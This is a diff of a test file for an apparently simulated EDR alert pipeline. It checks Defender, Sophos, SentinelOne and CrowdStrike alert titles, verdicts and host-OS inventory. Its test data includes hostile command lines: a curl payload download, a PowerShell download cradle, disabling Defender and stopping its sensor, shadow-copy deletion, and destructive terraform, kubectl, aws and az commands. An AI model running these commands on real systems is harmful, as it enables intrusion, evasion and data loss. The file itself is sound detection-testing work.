@@ -2,7 +2,7 @@ import { describe, it, expect, vi } from "vitest";
 vi.mock("server-only", () => ({}));
 
 import type { TelemetryEvent } from "@/lib/sim/types";
-import { isDetectableStep, MAX_PER_HOST, sensorAlertsForStory, sensorSilenced } from "./edrAlertsEveryHost";
+import { isCloudCliStep, isDetectableStep, MAX_PER_HOST, sensorAlertsForStory, sensorSilenced } from "./edrAlertsEveryHost";
 import { edrFacts } from "@/lib/logs/native/sources/edr-normalize";
 import { nativize } from "@/lib/logs/native";
 import { buildTeamTimeline, teamStoryFilter } from "@/lib/team/buildTimeline";
@@ -16,6 +16,10 @@ import { edrAlertFor } from "./processStart";
 import { buildInvestigationFromStory } from "./fromLiveStory";
 import { hostOsOf } from "@/lib/team/hostOs";
 import { MDE_ALERT_TITLES, MDE_FALLBACK_TITLE, mdeBehaviourTitle } from "@/lib/logs/native/sources/mde-alert-titles";
+import { falconPattern } from "@/lib/logs/native/sources/crowdstrike";
+import { s1ConfidenceLevel } from "./s1Verdict";
+import { COMPANY_ASSETS, companyHostOs } from "@/lib/sim/companyProfilesMeta";
+import { instantiateStory } from "@/app/(app)/dashboard/attackStories";
 
 /**
  * Every endpoint runs the session's EDR (Tal, 2026-12-11, T3V-011 kept): a detectable attack step a host logged
@@ -315,7 +319,7 @@ describe("MDE titles: TSA-048 real Defender for Endpoint titles, never built fro
     expect(mdeBehaviourTitle({ technique: "T1490", image: "vssadmin.exe" })).toBe("File backups were deleted");
     expect(mdeBehaviourTitle({ technique: "T1555.003", image: "cmd.exe" })).toBe("Possible theft of passwords and other sensitive web browser information");
     expect(mdeBehaviourTitle({ technique: "T1543.003", image: "AnyDesk.exe" })).toBe("Suspicious usage of remote management software");
-    expect(mdeBehaviourTitle({ technique: "T1053.005", image: "schtasks.exe" })).toBe("Suspicious Scheduled Task Process Launched");
+    expect(mdeBehaviourTitle({ technique: "T1053.005", image: "schtasks.exe" })).toBe("Suspicious Task Scheduler activity");
     expect(mdeBehaviourTitle({ technique: "T1105", image: "dash", unix: true })).toBe("Suspicious file or content ingress");
     expect(mdeBehaviourTitle({ technique: "T1649", image: "cfy.exe" })).toBe(MDE_FALLBACK_TITLE);
   });
@@ -385,5 +389,183 @@ describe("edrAlertsEveryHost: TSA-054 signed side-load host and image dedupe", (
       expect(alerts.filter(a => /statement_q3\.exe/i.test(a.ev.process?.name ?? "")), co).toEqual([]);
     }
     expect(ran).toBeGreaterThan(0);
+  }, 600_000);
+});
+
+// ── Fix round 2 2026-12-12 (TSA-052, 053, 056, 060, 063, 064, 065, 066, 067) ─────────────────────────────────
+
+describe("Sophos: TSA-063 Linux detect-only rule ids use LNX-", () => {
+  it("a detect-only alert on a Linux host prints LNX-DET-, never LINUX-", () => {
+    const s = row({ hostname: "web-01", mitre_technique: "T1105", mitre_tactic: "Command and Control",
+      process: { pid: 5150, name: "curl", path: "/usr/bin/curl", cmdline: "curl -o /tmp/x http://198.51.100.7/x", parent_name: "dash" } });
+    const a = sensorAlertsForStory([s], "Sophos Intercept X", attack)[0];
+    const rec = JSON.stringify(nativize(a, "globallogis", { edr: "sophos" } as never)!.record);
+    expect(rec).toMatch(/LNX-DET-/);
+    expect(rec).not.toMatch(/LINUX-DET-/);
+  });
+});
+
+describe("Sophos: TSA-053 the console title reads the SIEM event's threat when there is no detection_name", () => {
+  it("titleOfNativeLog falls back to threat, then name", () => {
+    const ev = { type: "Event::Endpoint::CoreBehavioralDetection", threat: "WIN-DET-EXEC-TOOL-DOWNLOAD-2", name: "Malicious behavior detected: 'WIN-DET-EXEC-TOOL-DOWNLOAD-2'" };
+    expect(titleOfNativeLog({ sourceId: "sophos", record: ev } as unknown as NativeLog)).toBe("WIN-DET-EXEC-TOOL-DOWNLOAD-2");
+    expect(titleOfNativeLog({ sourceId: "sophos", record: { name: "Malware detected: 'Mal/Generic-S' at '/var/www/x.php'" } } as unknown as NativeLog)).toMatch(/^Malware detected/);
+    expect(titleOfNativeLog({ sourceId: "sophos", record: { rawData: { detection_name: "Creds_3b" }, threat: "x" } } as unknown as NativeLog)).toBe("Creds_3b");
+  });
+  it("every engine alert on a Sophos company has a console title", () => {
+    let n = 0;
+    for (const id of ["web-inj-proto-shell", "web-template-injection-wiki", "web-upload-webshell", "tech-support-scam"]) {
+      if (!fits("globallogis", id)) continue;
+      for (const a of sensorOf(feedRows("globallogis", id))) {
+        expect(nativeAlertTitle(a.ev, "globallogis"), `${id} ${a.ans.original_id}`).toBeTruthy();
+        n++;
+      }
+    }
+    expect(n).toBeGreaterThan(0);
+  }, 600_000);
+});
+
+describe("SentinelOne: TSA-064 authored and engine threats follow one verdict rule", () => {
+  it("s1ConfidenceLevel: not mitigated under Protect is suspicious, mitigated is malicious", () => {
+    expect(s1ConfidenceLevel(false)).toBe("suspicious");
+    expect(s1ConfidenceLevel(true)).toBe("malicious");
+    expect(s1ConfidenceLevel(false, "detect")).toBe("malicious");
+  });
+  it("no SentinelOne threat on medcore reads malicious + not_mitigated under Protect, authored or engine", () => {
+    let n = 0, authored = 0;
+    for (const id of ["core-byovd-edr-killer", "core-dll-sideload", "core-rmm-first-stage", "core-lnk-zip-loader", "ai-agent-skill-host-cloud-azure"]) {
+      const story = ATTACK_STORIES.find(s => s.id === id);
+      if (!story || !fits("medcore", id)) continue;
+      for (const r of feedRows("medcore", id)) {
+        if (r.ev.source !== "edr" || !r.ev.is_detection) continue;
+        const rec = nativize(r.ev, "medcore")?.record as { threatInfo?: Record<string, unknown>; agentRealtimeInfo?: Record<string, unknown> } | undefined;
+        if (!rec?.threatInfo) continue;
+        n++;
+        if (!String(r.ans.original_id ?? "").includes("_sensor")) authored++;
+        const ti = rec.threatInfo;
+        expect(ti.confidenceLevel, `${id} ${r.ans.original_id}`).toBe(ti.mitigationStatus === "mitigated" ? "malicious" : "suspicious");
+      }
+    }
+    expect(n).toBeGreaterThan(0);
+    expect(authored).toBeGreaterThan(0);
+  }, 600_000);
+});
+
+describe("MDE titles: TSA-065, TSA-066 titles whose meaning fits the act", () => {
+  it("a .reg import or a Defender AV policy change is an attempt to turn off Defender Antivirus, not sensor tampering", () => {
+    expect(mdeBehaviourTitle({ technique: "T1685", image: "regedit.exe", cmdline: "regedit.exe /s C:\\Users\\a\\AppData\\Local\\Temp\\wd.reg" })).toBe("Attempt to turn off Microsoft Defender Antivirus protection");
+    expect(mdeBehaviourTitle({ technique: "T1562.001", image: "powershell.exe", cmdline: "Set-MpPreference -DisableRealtimeMonitoring $true" })).toBe("Attempt to turn off Microsoft Defender Antivirus protection");
+    expect(mdeBehaviourTitle({ technique: "T1685", image: "sc.exe", cmdline: "sc stop Sense" })).toBe("Tampering with the Microsoft Defender for Endpoint sensor");
+  });
+  it("cbv10 on nexacorp carries the Defender Antivirus title", () => {
+    if (!fits("nexacorp", "core-byovd-edr-killer")) return;
+    const a = sensorOf(feedRows("nexacorp", "core-byovd-edr-killer")).find(r => String(r.ans.original_id).startsWith("cbv10"));
+    if (!a) return;
+    const rec = nativize(a.ev, "nexacorp")!.record as Record<string, unknown>;
+    expect(String(rec.Title ?? (rec as { properties?: { Title?: string } }).properties?.Title)).toBe("Attempt to turn off Microsoft Defender Antivirus protection");
+  }, 600_000);
+  it("task creation is Task Scheduler activity; a task's own process is the launched title; a dropped tool is dropped and launched", () => {
+    expect(mdeBehaviourTitle({ technique: "T1053.005", image: "schtasks.exe", cmdline: "schtasks /create /tn x /tr y" })).toBe("Suspicious Task Scheduler activity");
+    expect(mdeBehaviourTitle({ technique: "T1053.005", image: "updater.exe", parent: "svchost.exe" })).toBe("Suspicious Scheduled Task Process Launched");
+    expect(mdeBehaviourTitle({ technique: "T1649", image: "cfy.exe", path: "C:\\Users\\d.okafor\\AppData\\Local\\Temp\\cfy.exe" })).toBe("Suspicious file dropped and launched");
+    expect(mdeBehaviourTitle({ technique: "T1556", image: "wsk.exe", path: "C:\\Users\\Public\\wsk.exe" })).toBe("Suspicious file dropped and launched");
+    expect(mdeBehaviourTitle({ technique: "T1649", image: "cfy.exe", path: "C:\\Windows\\System32\\cfy.exe" })).toBe(MDE_FALLBACK_TITLE);
+  });
+});
+
+describe("MDE: TSA-060 an engine alert lists its ATT&CK techniques", () => {
+  it("T1649 and T1556 engine alerts carry AttackTechniques", () => {
+    for (const [tech, re] of [["T1649", /Steal or Forge Authentication Certificates \(T1649\)/], ["T1556", /Modify Authentication Process \(T1556\)/]] as const) {
+      const a = sensorAlertsForStory([row({ mitre_technique: tech, mitre_tactic: "Credential Access" })], "Microsoft Defender for Endpoint", attack)[0];
+      const rec = nativize(a, "nexacorp", { edr: "mde" } as never)!.record as Record<string, unknown>;
+      const t = String(rec.AttackTechniques ?? (rec as { properties?: { AttackTechniques?: string } }).properties?.AttackTechniques);
+      expect(t, tech).not.toBe("[]");
+      expect(t, tech).toMatch(re);
+    }
+  });
+});
+
+describe("CrowdStrike: TSA-052 display_name is a CamelCase pattern name", () => {
+  it("documented patterns by behaviour, CamelCase technique otherwise, never a spaced sentence", () => {
+    expect(falconPattern({ technique: "T1218.005", image: "mshta.exe" })).toBe("SuspiciousMshta");
+    expect(falconPattern({ technique: "T1059.001", image: "powershell.exe", cmdline: "powershell -c (New-Object Net.WebClient).DownloadString('http://x')" })).toBe("PShellDownload");
+    expect(falconPattern({ technique: "T1204.002", image: "invoice.exe" })).toBe("UserExecution");
+    expect(falconPattern({ technique: "T1059.004", image: "dash", parent: "php-fpm8.2" })).toBe("WebServiceExecutesSuspiciousCommands");
+    expect(falconPattern({ technique: "T1105", image: "curl" }, "Ingress Tool Transfer")).toBe("IngressToolTransfer");
+    expect(falconPattern({})).toBe("UserExecution");
+  });
+  it("engine alerts print display_name == name, with no space", () => {
+    const a = sensorAlertsForStory([row({ mitre_technique: "T1555.003", mitre_tactic: "Credential Access" })], "CrowdStrike Falcon", attack)[0];
+    const rec = nativize(a, "rocketstack", { edr: "crowdstrike" } as never)!.record as Record<string, unknown>;
+    expect(String(rec.display_name)).toMatch(/^[A-Z][A-Za-z0-9]+$/);
+    expect(rec.display_name).toBe(rec.name);
+    expect(rec.technique).toMatch(/ /);
+  });
+});
+
+describe("edrAlertsEveryHost: TSA-056 no EDR alert on a cloud control-plane CLI", () => {
+  it("az, aws, gcloud, kubectl and terraform steps are not endpoint detections, whatever the technique", () => {
+    const az = row({ mitre_technique: "T1490", mitre_tactic: "Impact", process: { pid: 7388, name: "cmd.exe", path: "C:\\Windows\\System32\\cmd.exe",
+      cmdline: "cmd.exe /c \"C:\\Program Files\\Microsoft SDKs\\Azure\\CLI2\\wbin\\az.cmd\" storage account delete --name st --yes", parent_name: "node.exe" } });
+    expect(isCloudCliStep(az)).toBe(true);
+    expect(isDetectableStep(az)).toBe(false);
+    for (const cmd of ["aws s3 rb s3://b --force", "gcloud sql instances delete db", "kubectl delete ns prod", "terraform destroy -auto-approve"])
+      expect(isCloudCliStep({ process: { pid: 1, name: "bash", cmdline: cmd } } as TelemetryEvent), cmd).toBe(true);
+    const vss = row({ mitre_technique: "T1490", mitre_tactic: "Impact", process: { pid: 7390, name: "vssadmin.exe", path: "C:\\Windows\\System32\\vssadmin.exe", cmdline: "vssadmin delete shadows /all /quiet", parent_name: "cmd.exe" } });
+    expect(isDetectableStep(vss)).toBe(true);
+  });
+  it("ai-agent-prod-delete-azure: no engine alert on the az storage account delete step on any company", () => {
+    for (const co of COMPANIES) {
+      if (!fits(co, "ai-agent-prod-delete-azure")) continue;
+      const alerts = sensorOf(feedRows(co, "ai-agent-prod-delete-azure"));
+      expect(alerts.filter(a => /\baz(\.cmd)?"?\s+storage/i.test(a.ev.process?.cmdline ?? "")), co).toEqual([]);
+    }
+  }, 600_000);
+});
+
+describe("hostOs: TSA-067 the company inventory decides a host the story never describes", () => {
+  it("hostOsOf falls back to the inventory OS when the host has no endpoint rows", () => {
+    expect(hostOsOf("prod-srv-01", [], "rocketstack")).toBe("linux");
+    expect(hostOsOf("LAP-012", [], "rocketstack")).toBe("mac");
+    expect(hostOsOf("WS-ENG-3301", [], "rocketstack")).toBe("windows");
+    expect(hostOsOf("LAP-012", [])).toBe("windows");
+  });
+  it("instantiateStory re-homes a Windows-process host only onto a Windows host of the inventory", () => {
+    const win = ATTACK_STORIES.filter(s => s.teamOnly && fits("rocketstack", s.id)).slice(0, 40);
+    let checked = 0;
+    for (const s of win) {
+      const out = instantiateStory(s, [], undefined, "rocketstack", () => 0.37, { seed: "os-1" });
+      for (const e of out.events) {
+        if (!e.hostname || !COMPANY_ASSETS.rocketstack.hostOs?.[e.hostname] || !["edr", "sysmon", "windows_security", "av", "linux_audit"].includes(e.source)) continue;
+        const winProc = /^[A-Za-z]:\\/.test(e.process?.path ?? "") || e.source === "windows_security";
+        if (winProc) { expect(companyHostOs("rocketstack", e.hostname), `${s.id} ${e.id} ${e.hostname}`).toBe("windows"); checked++; }
+      }
+    }
+    expect(checked).toBeGreaterThan(0);
+  });
+});
+
+describe("TSA-067 sweep: on rocketstack no host shows a process of an OS other than its inventory OS", () => {
+  it("every team story, its decoys and its twist: a listed host's endpoint rows run only its inventory OS", () => {
+    const inv = COMPANY_ASSETS.rocketstack.hostOs ?? {};
+    const ENDPOINT = new Set(["edr", "av", "sysmon", "windows_security", "linux_audit"]);
+    const winOf = (e: TelemetryEvent) => e.source === "windows_security" || [e.process?.path, e.process?.name, e.process?.parent_name]
+      .some(p => !!p && (/^[A-Za-z]:[\\/]/.test(p) || (/\.(exe|ps1|bat|cmd|dll)$/i.test(p) && !p.startsWith("/"))));
+    const unixOf = (e: TelemetryEvent) => e.source === "linux_audit" || [e.process?.path, e.process?.name, e.process?.parent_name].some(p => !!p && p.startsWith("/"));
+    const bad: string[] = [];
+    let stories = 0;
+    for (const s of ATTACK_STORIES.filter(x => x.teamOnly)) {
+      if (!fits("rocketstack", s.id)) continue;
+      stories++;
+      for (const r of feedRows("rocketstack", s.id, `os-sweep-${s.id}`, "medium")) {
+        const h = r.ev.hostname;
+        const os = h ? inv[h] : undefined;
+        if (!os || !ENDPOINT.has(r.ev.source)) continue;
+        if ((os === "windows" && unixOf(r.ev) && !winOf(r.ev)) || (os !== "windows" && winOf(r.ev)))
+          bad.push(`${s.id} ${r.ans.original_id} ${h} (${os}): ${r.ev.process?.name ?? r.ev.source}`);
+      }
+    }
+    expect(stories).toBeGreaterThan(20);
+    expect(bad).toEqual([]);
   }, 600_000);
 });
